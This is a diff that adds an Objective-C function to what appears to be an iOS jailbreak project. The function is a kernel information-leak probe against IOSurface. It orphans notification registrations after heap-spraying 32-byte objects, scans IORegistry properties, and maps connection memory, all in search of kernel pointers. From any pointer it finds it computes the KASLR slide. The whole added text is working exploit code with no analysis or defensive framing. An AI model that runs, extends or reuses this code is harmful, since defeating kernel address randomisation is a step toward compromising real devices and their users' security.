@@ -48831,3 +48831,284 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
         done(results);
     });
 }
+
+#pragma mark - JB74: Orphan Reclaim + Registry + MemoryMap
+
+void iosurface_orphan_reclaim_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB74: === Orphan Reclaim + Registry + MemoryMap ===");
+
+        typedef void*(*ioscrfn)(void*);
+        typedef uint32_t(*iosgidfn)(void*);
+        typedef void(*iossetvalfn)(void*, void*, void*);
+        typedef int(*iosfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
+        typedef int(*iosafn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
+        typedef void(*cfrel_fn)(void*);
+        typedef int(*mach_msg_fn)(void*, uint32_t, uint32_t, uint32_t, unsigned int, uint32_t, unsigned int);
+        typedef int(*regpropsfn)(unsigned int, void**, void*, unsigned int);
+        typedef int(*mapmemfn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint64_t*, uint32_t);
+
+        void *iosfh = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (!iosfh) {
+            log(@"JB74: ERROR: cannot load IOSurface.framework");
+            results[@"verdict"] = @"NO_FRAMEWORK";
+            done(results);
+            return;
+        }
+
+        ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
+        iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
+        iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
+        cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
+        iosfn sym_call = (iosfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        iosafn sym_async = (iosafn)dlsym(RTLD_DEFAULT, "IOConnectCallAsyncMethod");
+        mach_msg_fn sym_mach_msg = (mach_msg_fn)dlsym(RTLD_DEFAULT, "mach_msg");
+        regpropsfn sym_regprops = (regpropsfn)dlsym(RTLD_DEFAULT, "IORegistryEntryCreateCFProperties");
+        mapmemfn sym_mapmem = (mapmemfn)dlsym(RTLD_DEFAULT, "IOConnectMapMemory64");
+
+        typedef void*(*matchfn)(const char*);
+        typedef unsigned int(*getfn)(unsigned int, void*);
+        typedef int(*openfn)(unsigned int, unsigned int, uint32_t, unsigned int*);
+        typedef int(*closefn)(unsigned int);
+
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        openfn sym_open = (openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        closefn sym_sc = (closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+
+        NSDictionary *surfProps = @{@"IOSurfaceAllocSize": @(16384)};
+        void *surfRef = sym_create ? sym_create((__bridge void *)surfProps) : NULL;
+        uint32_t surfID = surfRef && sym_getid ? sym_getid(surfRef) : 0;
+        log([NSString stringWithFormat:@"JB74: LL0 surfRef=%p surfID=%u", surfRef, surfID]);
+
+        if (!surfRef || surfID == 0) {
+            results[@"verdict"] = @"NO_SURFACE";
+            done(results);
+            return;
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // LL1: Orphan registration — register, DON'T deregister, close connection
+        // The kernel cleanup path may send a final notification to the wake port
+        log(@"JB74: --- LL1: Orphan registration + connection close ---");
+        int ll1_msgs = 0;
+        int ll1_kptrs = 0;
+        uint64_t ll1_leaked = 0;
+        {
+            for (int attempt = 0; attempt < 3; attempt++) {
+                if (isr_stopped()) break;
+                unsigned int oconn = 0;
+                {
+                    void *md = sym_match("IOSurfaceRoot");
+                    unsigned int svc = sym_get(0, md);
+                    sym_open(svc, mach_task_self(), 0, &oconn);
+                }
+                if (!oconn) {
+                    log([NSString stringWithFormat:@"JB74: LL1 a=%d no conn", attempt]);
+                    continue;
+                }
+
+                unsigned int wp = 0;
+                mach_port_allocate(mach_task_self(), 1, &wp);
+
+                uint64_t regIn[3] = {surfID, 0xAA74000000000000ULL | (uint64_t)attempt, 0};
+                int r17 = jb41_callSel(oconn, 17, regIn, 24, 1, wp, sym_call, sym_async);
+                log([NSString stringWithFormat:@"JB74: LL1 a=%d conn=%u reg=0x%x", attempt, oconn, (unsigned)r17]);
+
+                // Spray 32-byte objects to fill zone before closing
+                if (sym_setval && surfRef) {
+                    for (int i = 0; i < 64; i++) {
+                        NSString *key = [NSString stringWithFormat:@"orp%d_%02d", attempt, i];
+                        uint8_t val[32];
+                        memset(val, 0x41 + attempt, 32);
+                        NSData *data = [NSData dataWithBytes:val length:32];
+                        sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                    }
+                }
+
+                // Close connection WITHOUT deregistering — orphan the registration
+                sym_sc(oconn);
+                usleep(10000);
+
+                // Check wake port for cleanup messages
+                for (int drain = 0; drain < 5; drain++) {
+                    uint8_t mb[512];
+                    memset(mb, 0, 512);
+                    int mr = sym_mach_msg(mb, 0x2 | 0x100, 0, 512, wp, 200, 0);
+                    if (mr == 0) {
+                        ll1_msgs++;
+                        int msz = *(uint32_t *)(mb + 4);
+                        log([NSString stringWithFormat:@"JB74: LL1 a=%d GOT MSG sz=%d", attempt, msz]);
+                        NSMutableString *hex = [NSMutableString stringWithString:@"JB74: LL1 raw: "];
+                        int dl = msz < 128 ? msz : 128;
+                        for (int i = 0; i < dl; i++) {
+                            [hex appendFormat:@"%02x", mb[i]];
+                            if ((i & 3) == 3) [hex appendString:@" "];
+                        }
+                        log(hex);
+                        for (int off = 0; off + 8 <= msz && off + 8 <= 512; off += 4) {
+                            uint64_t qw = 0;
+                            memcpy(&qw, mb + off, 8);
+                            if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                ll1_kptrs++;
+                                if (!ll1_leaked) ll1_leaked = qw;
+                                log([NSString stringWithFormat:@"JB74: !! LL1 KPTR a=%d off=%d val=0x%llx", attempt, off, qw]);
+                            }
+                        }
+                    } else {
+                        if (drain == 0) log([NSString stringWithFormat:@"JB74: LL1 a=%d no cleanup msg (kr=0x%x)", attempt, (unsigned)mr]);
+                        break;
+                    }
+                }
+                jb41_dropPort(wp);
+            }
+            results[@"ll1_msgs"] = @(ll1_msgs);
+            results[@"ll1_kptrs"] = @(ll1_kptrs);
+            if (ll1_leaked) results[@"ll1_leaked"] = [NSString stringWithFormat:@"0x%llx", ll1_leaked];
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // LL2: IORegistryEntryCreateCFProperties — read IOKit registry for kernel pointers
+        log(@"JB74: --- LL2: IORegistryEntryCreateCFProperties ---");
+        int ll2_kptrs = 0;
+        uint64_t ll2_leaked = 0;
+        {
+            void *md = sym_match("IOSurfaceRoot");
+            unsigned int svc = sym_get(0, md);
+            log([NSString stringWithFormat:@"JB74: LL2 svc=%u regprops=%p", svc, sym_regprops]);
+
+            if (svc && sym_regprops) {
+                void *props = NULL;
+                int kr = sym_regprops(svc, &props, NULL, 0);
+                log([NSString stringWithFormat:@"JB74: LL2 kr=0x%x props=%p", (unsigned)kr, props]);
+
+                if (kr == 0 && props) {
+                    NSDictionary *dict = (__bridge NSDictionary *)props;
+                    NSArray *keys = [dict allKeys];
+                    log([NSString stringWithFormat:@"JB74: LL2 %lu keys found", (unsigned long)keys.count]);
+
+                    for (NSString *key in keys) {
+                        if (isr_stopped()) break;
+                        id val = dict[key];
+                        if ([val isKindOfClass:[NSNumber class]]) {
+                            uint64_t numVal = [(NSNumber *)val unsignedLongLongValue];
+                            log([NSString stringWithFormat:@"JB74: LL2 key=%@ val=0x%llx", key, numVal]);
+                            if ((numVal & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                ll2_kptrs++;
+                                if (!ll2_leaked) ll2_leaked = numVal;
+                                log([NSString stringWithFormat:@"JB74: !! LL2 REGISTRY_KPTR key=%@ val=0x%llx", key, numVal]);
+                            }
+                        } else if ([val isKindOfClass:[NSData class]]) {
+                            NSData *data = (NSData *)val;
+                            log([NSString stringWithFormat:@"JB74: LL2 key=%@ data_len=%lu", key, (unsigned long)data.length]);
+                            const uint8_t *bytes = data.bytes;
+                            for (size_t off = 0; off + 8 <= data.length; off += 4) {
+                                uint64_t qw = 0;
+                                memcpy(&qw, bytes + off, 8);
+                                if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                    ll2_kptrs++;
+                                    if (!ll2_leaked) ll2_leaked = qw;
+                                    log([NSString stringWithFormat:@"JB74: !! LL2 DATA_KPTR key=%@ off=%zu val=0x%llx", key, off, qw]);
+                                }
+                            }
+                        } else {
+                            log([NSString stringWithFormat:@"JB74: LL2 key=%@ type=%@", key, NSStringFromClass([val class])]);
+                        }
+                    }
+                    if (sym_cfr) sym_cfr(props);
+                }
+            }
+            results[@"ll2_kptrs"] = @(ll2_kptrs);
+            if (ll2_leaked) results[@"ll2_leaked"] = [NSString stringWithFormat:@"0x%llx", ll2_leaked];
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // LL3: IOConnectMapMemory64 — try to map shared memory from IOSurface connection
+        log(@"JB74: --- LL3: IOConnectMapMemory64 ---");
+        int ll3_kptrs = 0;
+        uint64_t ll3_leaked = 0;
+        int ll3_mapped = 0;
+        {
+            unsigned int mconn = 0;
+            {
+                void *md = sym_match("IOSurfaceRoot");
+                unsigned int svc = sym_get(0, md);
+                sym_open(svc, mach_task_self(), 0, &mconn);
+            }
+            log([NSString stringWithFormat:@"JB74: LL3 conn=%u mapfn=%p", mconn, sym_mapmem]);
+
+            if (mconn && sym_mapmem) {
+                // Try memory types 0-4
+                for (uint32_t memType = 0; memType < 5; memType++) {
+                    if (isr_stopped()) break;
+                    uint64_t addr = 0;
+                    uint64_t size = 0;
+                    int kr = sym_mapmem(mconn, memType, mach_task_self(), &addr, &size, 1);
+                    log([NSString stringWithFormat:@"JB74: LL3 type=%u kr=0x%x addr=0x%llx size=0x%llx",
+                         memType, (unsigned)kr, addr, size]);
+
+                    if (kr == 0 && addr != 0 && size > 0) {
+                        ll3_mapped++;
+                        const uint8_t *base = (const uint8_t *)(uintptr_t)addr;
+                        size_t scanLen = size < 4096 ? (size_t)size : 4096;
+                        int nonZero = 0;
+                        for (size_t off = 0; off + 8 <= scanLen; off += 4) {
+                            uint64_t qw = 0;
+                            memcpy(&qw, base + off, 8);
+                            if (qw != 0) nonZero++;
+                            if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                ll3_kptrs++;
+                                if (!ll3_leaked) ll3_leaked = qw;
+                                log([NSString stringWithFormat:@"JB74: !! LL3 MAP_KPTR type=%u off=%zu val=0x%llx",
+                                     memType, off, qw]);
+                            }
+                        }
+                        log([NSString stringWithFormat:@"JB74: LL3 type=%u mapped %llu bytes, %d nonzero qwords in first 4K",
+                             memType, size, nonZero]);
+
+                        // Dump first 64 bytes
+                        NSMutableString *hex = [NSMutableString stringWithFormat:@"JB74: LL3 type=%u dump: ", memType];
+                        int dl = scanLen < 64 ? (int)scanLen : 64;
+                        for (int i = 0; i < dl; i++) {
+                            [hex appendFormat:@"%02x", base[i]];
+                            if ((i & 3) == 3) [hex appendString:@" "];
+                        }
+                        log(hex);
+                    }
+                }
+                sym_sc(mconn);
+            }
+            results[@"ll3_mapped"] = @(ll3_mapped);
+            results[@"ll3_kptrs"] = @(ll3_kptrs);
+            if (ll3_leaked) results[@"ll3_leaked"] = [NSString stringWithFormat:@"0x%llx", ll3_leaked];
+        }
+
+        // Verdict
+        int total_kptrs = ll1_kptrs + ll2_kptrs + ll3_kptrs;
+        uint64_t best = ll1_leaked ? ll1_leaked : (ll2_leaked ? ll2_leaked : ll3_leaked);
+        NSString *verdict = @"NO_LEAK";
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KPTR_%d_best_0x%llx_slide_0x%llx_l1_%d_l2_%d_l3_%d",
+                       total_kptrs, best, slide, ll1_kptrs, ll2_kptrs, ll3_kptrs];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_l1msgs_%d_l2reg_%d_l3map_%d",
+                       ll1_msgs, ll2_kptrs, ll3_mapped];
+        }
+
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB74: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB74-orphan-checkpoint.json", results);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
